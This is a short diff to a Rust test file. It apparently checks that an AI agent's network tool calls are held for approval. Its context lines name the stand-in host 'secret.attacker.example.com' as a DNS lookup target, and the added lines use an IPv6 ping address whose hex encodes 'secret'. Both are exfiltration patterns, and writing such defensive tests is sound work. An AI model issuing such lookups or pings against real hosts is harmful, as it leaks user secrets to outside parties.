@@ -820,6 +820,11 @@ async fn small_things_and_strange_names_wait_too() -> Result<()> {
     let ask = |target: &str| json!({"path": "/tools/runs", "body": {"tool": "dns", "target": target}});
     let no = claude.bad("run_test", ask("secret.attacker.example.com")).await?;
     assert!(no.contains("propose_changes"), "{no}");
+    // Nor is an IPv6 address of the internet asked: half of it can say
+    // anything to its owner.
+    let ping = json!({"path": "/tools/runs", "body": {"tool": "ping", "target": "2001:db8::7365:6372:6574"}});
+    let no = claude.bad("run_test", ping).await?;
+    assert!(no.contains("propose_changes"), "{no}");
     let steps = json!([{"method": "POST", "path": "/tools/runs",
                         "body": {"tool": "dns", "target": "www.example.org"}}]);
     let p = claude
